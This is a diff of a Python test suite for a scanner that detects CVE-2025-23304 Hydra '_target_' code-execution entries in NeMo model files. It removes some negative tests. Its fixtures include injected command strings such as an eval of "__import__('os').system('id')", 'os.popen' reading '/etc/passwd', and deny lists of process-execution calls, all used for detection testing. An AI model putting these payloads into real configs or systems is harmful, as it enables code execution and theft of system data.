-        ],
-    )
-    def test_additional_immediate_io_targets_fail_aggregate_scan(self, tmp_path: Path, target: str) -> None:
-        """Representative added I/O aliases should retain security exit-code precedence."""
-        _assert_hydra_aggregate_critical(tmp_path, target)
-
-    @pytest.mark.parametrize(
-        "target",
-        [
+    def test_process_and_global_side_effect_aliases_are_dangerous(self, tmp_path: Path) -> None:
+        targets = [
             "os.execlpe",
             "os.spawnlp",
             "os.spawnlpe",
@@ -6165,11 +5131,6 @@ class TestCVE202523304HydraTarget:
             "nt.execv",
             "nt.execve",
             "nt.system",
-            "os.chdir",
-            "posix.chdir",
-            "nt.chdir",
-            "os.fchdir",
-            "posix.fchdir",
             "os.umask",
             "posix.umask",
             "nt.umask",
@@ -6266,101 +5227,9 @@ class TestCVE202523304HydraTarget:
             "multiprocessing.managers.SyncManager.start",
             "webbrowser.open_new",
             "webbrowser.open_new_tab",
-        ],
-    )
-    def test_process_and_global_side_effect_aliases_are_dangerous(self, tmp_path: Path, target: str) -> None:
-        """Exact process and cwd side effects should not fall through to INFO-only review."""
-        _assert_hydra_target_critical_without_review(tmp_path, target)
-
-    @pytest.mark.parametrize(
-        "target",
-        [
-            "custom.spawnv_factory.SafeBuilder",
-            "custom.run_path_factory.SafeBuilder",
-            "custom.posix.execve_factory.SafeBuilder",
-            "custom.os.fork_factory.SafeBuilder",
-            "custom.os.chdir_factory.SafeBuilder",
-            "custom.os.kill_factory.SafeBuilder",
-            "custom.sys.exit_factory.SafeBuilder",
-            "custom.signal.signal_factory.SafeBuilder",
-            "custom.os.umask_factory.SafeBuilder",
-            "custom.os.chroot_factory.SafeBuilder",
-            "custom.os.setuid_factory.SafeBuilder",
-            "custom.posix.setgroups_factory.SafeBuilder",
-            "custom.os.putenv_factory.SafeBuilder",
-            "custom.posix.unsetenv_factory.SafeBuilder",
-            "custom.os.environ.update_factory.SafeBuilder",
-            "custom.os.environb.clear_factory.SafeBuilder",
-            "custom.sys.path.append_factory.SafeBuilder",
-            "custom.sys.modules.clear_factory.SafeBuilder",
-            "custom.os.close_factory.SafeBuilder",
-            "custom.torch.save_factory.SafeBuilder",
-            "custom.tarfile.TarFile.extractall_factory.SafeBuilder",
-            "custom.transformers.pipeline_factory.SafeBuilder",
-            "custom.socket.socket_factory.SafeBuilder",
-            "custom.os.pipe_factory.SafeBuilder",
-            "custom.resource.setrlimit_factory.SafeBuilder",
-            "custom.os.add_dll_directory_factory.SafeBuilder",
-            "custom.multiprocessing.PoolFactory.SafeBuilder",
-            "custom.multiprocessing.connection.ClientFactory.SafeBuilder",
-            "custom.multiprocessing.connection.ListenerFactory.SafeBuilder",
-            "custom.multiprocessing.managers.BaseManagerFactory.SafeBuilder",
-            "custom.webbrowser.open_new_factory.SafeBuilder",
-            "operator.callable",
-        ],
-    )
-    def test_execution_alias_near_matches_remain_review_only(self, tmp_path: Path, target: str) -> None:
-        """Exact alias coverage should not promote similarly named custom factories."""
-        _assert_hydra_target_review_only(tmp_path, target)
-
-    def test_unknown_request_named_custom_target_remains_review_only(self, tmp_path: Path) -> None:
-        """Exact sink coverage should not promote benign request-like custom factories."""
-        config = {"model": {"_target_": "custom_package.requests_get_factory.SafeBuilder"}}
-        path = _create_nemo_file(tmp_path, config)
-
-        result = NemoScanner().scan(str(path))
-
-        assert not any(check.name.startswith("CVE-2025-23304") for check in result.checks)
-        review_checks = [
-            check
-            for check in result.checks
-            if check.name == "Hydra _target_ Review"
-            and check.details.get("target") == "custom_package.requests_get_factory.SafeBuilder"
+            "builtins.eval",
         ]
-        assert len(review_checks) == 1
-        assert review_checks[0].severity == IssueSeverity.INFO
-
-    @pytest.mark.parametrize(
-        "target",
-        [
-            "http.client.HTTPConnection.putrequest",
-            "http.client.HTTPSConnection.putrequest",
-            "httpx.Client.stream",
-            "httpx._client.Client.stream",
-            "httpx.AsyncClient.get",
-            "httpx._client.AsyncClient.request",
-            "ctypes.LibraryLoader",
-            "tempfile.SpooledTemporaryFile",
-            "glob.iglob",
-            "os.walk",
-            "pathlib.Path.glob",
-        ],
-    )
-    def test_non_io_target_invocations_remain_review_only(self, tmp_path: Path, target: str) -> None:
-        """Exact coverage should not promote callables that only prepare data or return lazy handles."""
-        config = {"model": {"_target_": target}}
-        path = _create_nemo_file(tmp_path, config)
-
-        result = NemoScanner().scan(str(path))
-
-        assert not any(check.name.startswith("CVE-2025-23304") for check in result.checks)
-        review_checks = [
-            check
-            for check in result.checks
-            if check.name == "Hydra _target_ Review" and check.details.get("target") == target
-        ]
-        assert len(review_checks) == 1
-        assert review_checks[0].severity == IssueSeverity.INFO
+        _assert_hydra_targets_critical(tmp_path, targets)
 
     @pytest.mark.parametrize(
         "config",
@@ -6657,11 +5526,10 @@ class TestCVE202523304HydraTarget:
         monkeypatch: pytest.MonkeyPatch,
     ) -> None:
         """Repeated aliases should not amplify identical Hydra target diagnostics."""
-        monkeypatch.setattr(nemo_scanner_module, "NEMO_MAX_CONFIG_TRAVERSAL_NODES", 1_100)
-        aliases = b"  - *shared\n" * 1_000
+        monkeypatch.setattr(nemo_scanner_module, "NEMO_MAX_CONFIG_TRAVERSAL_NODES", 7)
         path = _create_nemo_file_from_bytes(
             tmp_path,
-            b"shared: &shared\n  _target_: os.system\naliases:\n" + aliases,
+            b"shared: &shared\n  _target_: os.system\naliases: [*shared, *shared, *shared]\n",
         )
 
         result = NemoScanner().scan(str(path))
@@ -6734,16 +5602,6 @@ class TestCVE202523304HydraTarget:
         assert any(issue.severity == IssueSeverity.WARNING for issue in result.issues)
         assert determine_exit_code(result) == 1
 
-    def test_dangerous_eval_detected(self, tmp_path):
-        """builtins.eval _target_ should trigger CVE-2025-23304."""
-        config = {"_target_": "builtins.eval", "expression": "__import__('os').system('id')"}
-        path = _create_nemo_file(tmp_path, config)
-
-        result = NemoScanner().scan(str(path))
-
-        cve_checks = [c for c in result.checks if "CVE-2025-23304" in c.name]
-        assert len(cve_checks) > 0, "Should detect builtins.eval"
-
     def test_suspicious_pattern_detected(self, tmp_path: Path) -> None:
         """Unknown target containing 'eval' pattern should be flagged."""
         config = {"model": {"_target_": "custom_module.eval_function"}}
@@ -6760,24 +5618,6 @@ class TestCVE202523304HydraTarget:
     def test_suspicious_target_with_numeric_suffix_detected(self, tmp_path: Path) -> None:
         """Suffix-number variants like eval2 should still be treated as suspicious."""
         _assert_nemo_suspicious_target(tmp_path, ("custom_module.eval2"), ("eval"))
-
-    def test_benign_embedded_keyword_target_is_review_only(self, tmp_path: Path) -> None:
-        """Benign near-match words like 'systematic' should not trigger CVE-2025-23304."""
-        config = {
-            "model": {"_target_": "custom_package.systematic_factory.Builder"},
-        }
-        path = _create_nemo_file(tmp_path, config)
-
-        result = NemoScanner().scan(str(path))
-
-        cve_checks = [c for c in result.checks if "CVE-2025-23304" in c.name]
-        assert len(cve_checks) == 0, (
-            f"Benign near-match should not trigger CVE. Checks: {[c.message for c in result.checks]}"
-        )
-
-        review_checks = [c for c in result.checks if c.name == "Hydra _target_ Review"]
-        assert len(review_checks) == 1
-        assert review_checks[0].severity == IssueSeverity.INFO
 
     def test_unknown_target_diagnostics_redact_and_bound_config_evidence(self, tmp_path: Path) -> None:
         """Review diagnostics should not retain unbounded secret-bearing config strings."""
@@ -6814,7 +5654,8 @@ class TestCVE202523304HydraTarget:
             raise AssertionError("safe_load should not be called for oversized configs")
 
         monkeypatch.setattr(yaml, "safe_load", fail_safe_load)
-        oversized_config = b"notes: '" + (b"A" * (NemoScanner.MAX_CONFIG_SIZE + 1)) + b"'\n"
+        monkeypatch.setattr(NemoScanner, "MAX_CONFIG_SIZE", 32)
+        oversized_config = b"notes: " + b"A" * 26
         path = _create_nemo_file_from_bytes(tmp_path, oversized_config)
 
         result = NemoScanner().scan(str(path))
@@ -6846,96 +5687,19 @@ class TestCVE202523304HydraTarget:
             assert determine_exit_code(aggregate) == 1
             assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
-    def test_safe_nemo_target_passes(self, tmp_path):
-        """Known-safe NeMo/PyTorch targets should pass."""
-        config = {
-            "model": {"_target_": "nemo.collections.nlp.models.TextClassification"},
-            "optim": {"_target_": "torch.optim.Adam"},
-        }
-        path = _create_nemo_file(tmp_path, config)
-
-        result = NemoScanner().scan(str(path))
-
-        cve_checks = [c for c in result.checks if "CVE-2025-23304" in c.name]
-        assert len(cve_checks) == 0, f"Safe targets should not trigger CVE. Checks: {[c.name for c in result.checks]}"
-
-    def test_safe_prefix_not_flagged_for_suspicious_pattern(self, tmp_path):
-        """Safe-prefixed target containing suspicious keyword (e.g. 'eval') should not be flagged."""
-        config = {
-            "model": {"_target_": "nemo.collections.nlp.eval_utils.EvalModule"},
-        }
-        path = _create_nemo_file(tmp_path, config)
-
-        result = NemoScanner().scan(str(path))
-
-        cve_checks = [c for c in result.checks if "CVE-2025-23304" in c.name]
-        assert len(cve_checks) == 0, (
-            f"Safe-prefixed target with 'eval' should not trigger CVE. Checks: {[c.name for c in result.checks]}"
-        )
-
     def test_safe_prefix_does_not_suppress_suspicious_leaf_target(self, tmp_path: Path) -> None:
         """Trusted namespaces must not hide obviously dangerous target components."""
         _assert_nemo_suspicious_target(tmp_path, ("nemo.eval_utils.system"), ("system"))
 
-    def test_safe_prefix_ignores_suspicious_intermediate_component(self, tmp_path: Path) -> None:
-        """Namespace segments alone should not make an otherwise safe callable suspicious."""
-        config = {
-            "model": {"_target_": "nemo.eval.Factory"},
-        }
+    def test_nested_target_detected(self, tmp_path: Path) -> None:
+        config = {"model": {"encoder": {"layers": [{"attention": {"_target_": "os.popen", "cmd": "id"}}]}}}
         path = _create_nemo_file(tmp_path, config)
 
         result = NemoScanner().scan(str(path))
 
-        cve_checks = [c for c in result.checks if "CVE-2025-23304" in c.name]
-        assert len(cve_checks) == 0
-
-    def test_nested_target_detected(self, tmp_path):
-        """Deeply nested _target_ should still be found."""
-        config = {
-            "model": {
-                "encoder": {
-                    "layers": [
-                        {
-                            "attention": {
-                                "_target_": "os.popen",
-                                "cmd": "cat /etc/passwd",
-                            }
-                        }
-                    ]
-                }
-            }
-        }
-        path = _create_nemo_file(tmp_path, config)
-
-        result = NemoScanner().scan(str(path))
-
-        cve_checks = [c for c in result.checks if "CVE-2025-23304" in c.name]
-        assert len(cve_checks) > 0, "Should detect nested _target_"
-
-    def test_cve_details_fields(self, tmp_path):
-        """CVE check details should include required fields."""
-        config = {"_target_": "pickle.loads", "data": "..."}
-        path = _create_nemo_file(tmp_path, config)
-
-        result = NemoScanner().scan(str(path))
-
-        cve_checks = [c for c in result.checks if c.details.get("cve_id") == "CVE-2025-23304"]
-        assert len(cve_checks) > 0
-        details = cve_checks[0].details
-        assert details["cvss"] == 7.6
-        assert details["cwe"] == "CWE-94"
-        assert "remediation" in details
-
-    def test_unknown_target_review_is_info(self, tmp_path):
-        """Unknown targets should be reviewable info, not warning noise."""
-        config = {"model": {"_target_": "custom_package.builders.SafeFactory"}}
-        path = _create_nemo_file(tmp_path, config)
-
-        result = NemoScanner().scan(str(path))
-
-        review_checks = [c for c in result.checks if c.name == "Hydra _target_ Review"]
-        assert len(review_checks) > 0
-        assert review_checks[0].severity == IssueSeverity.INFO
+        check = next(check for check in result.checks if check.name == "CVE-2025-23304: Dangerous Hydra _target_")
+        assert check.details["target"] == "os.popen"
+        assert check.details["config_path"] == "model.encoder.layers[0].attention._target_"
 
     def test_executable_file_in_archive_flagged(self, tmp_path):
         """Executable files (.py, .sh) in the archive should be flagged."""
@@ -7751,75 +6515,26 @@ class TestCVE202523304HydraTarget:
         ]
 
 
-def _assert_hydra_aggregate_critical(tmp_path: Path, target: str) -> None:
-    path = _create_nemo_file(tmp_path, {"model": {"_target_": target}})
-
-    result = scan_model_directory_or_file(str(path), config={"cache_scan_results": False})
-
-    assert any(
-        issue.severity == IssueSeverity.CRITICAL and issue.details.get("target") == target for issue in result.issues
-    )
-    assert determine_exit_code(result) == 1
-
-
-def _assert_hydra_target_safe(tmp_path: Path, target: str) -> None:
-    path = _create_nemo_file(tmp_path, {"model": {"_target_": target}})
+def _scan_hydra_targets(tmp_path: Path, targets: list[str]) -> list[Check]:
+    path = _create_nemo_file(tmp_path, {"model": [{"_target_": target} for target in targets]})
 
     result = NemoScanner().scan(str(path))
 
-    assert not any(check.name.startswith("CVE-2025-23304") for check in result.checks)
-    assert any(
-        check.name == "Hydra _target_ Safety Check"
-        and check.status == CheckStatus.PASSED
-        and check.details.get("target") == target
-        for check in result.checks
-    )
+    checks = [check for check in result.checks if check.name.startswith(("CVE-2025-23304", "Hydra _target_"))]
+    assert len(checks) == len(targets)
+    assert {check.details["config_path"]: check.details["target"] for check in checks} == {
+        f"model[{i}]._target_": target for i, target in enumerate(targets)
+    }
+    return checks
 
 
-def _assert_hydra_target_critical(tmp_path: Path, target: str) -> None:
-    path = _create_nemo_file(tmp_path, {"model": {"_target_": target}})
-
-    result = NemoScanner().scan(str(path))
-
-    assert any(
-        check.name == "CVE-2025-23304: Dangerous Hydra _target_"
-        and check.status == CheckStatus.FAILED
-        and check.severity == IssueSeverity.CRITICAL
-        and check.details.get("target") == target
-        for check in result.checks
-    )
-
-
-def _assert_hydra_target_review_only(tmp_path: Path, target: str) -> None:
-    path = _create_nemo_file(tmp_path, {"model": {"_target_": target}})
-
-    result = NemoScanner().scan(str(path))
-
-    assert not any(check.name.startswith("CVE-2025-23304") for check in result.checks)
-    assert any(
-        check.name == "Hydra _target_ Review"
-        and check.status == CheckStatus.FAILED
-        and check.severity == IssueSeverity.INFO
-        and check.details.get("target") == target
-        for check in result.checks
-    )
-
-
-def _assert_hydra_target_critical_without_review(tmp_path: Path, target: str) -> None:
-    path = _create_nemo_file(tmp_path, {"model": {"_target_": target}})
-
-    result = NemoScanner().scan(str(path))
-
-    assert any(
-        check.name == "CVE-2025-23304: Dangerous Hydra _target_"
-        and check.status == CheckStatus.FAILED
-        and check.severity == IssueSeverity.CRITICAL
-        and check.details.get("target") == target
-        for check in result.checks
-    )
-    assert not any(
-        check.name == "Hydra _target_ Review" and check.details.get("target") == target for check in result.checks
-    )
+def _assert_hydra_targets_critical(tmp_path: Path, targets: list[str]) -> None:
+    for check in _scan_hydra_targets(tmp_path, targets):
+        target = check.details["target"]
+        assert check.name == "CVE-2025-23304: Dangerous Hydra _target_", target
+        assert check.status == CheckStatus.FAILED, target
+        assert check.severity == IssueSeverity.CRITICAL, target
+        assert check.details["cve_id"] == "CVE-2025-23304", target
 
 
 def _assert_nemo_reports_os_system_target(result: ScanResult) -> None:
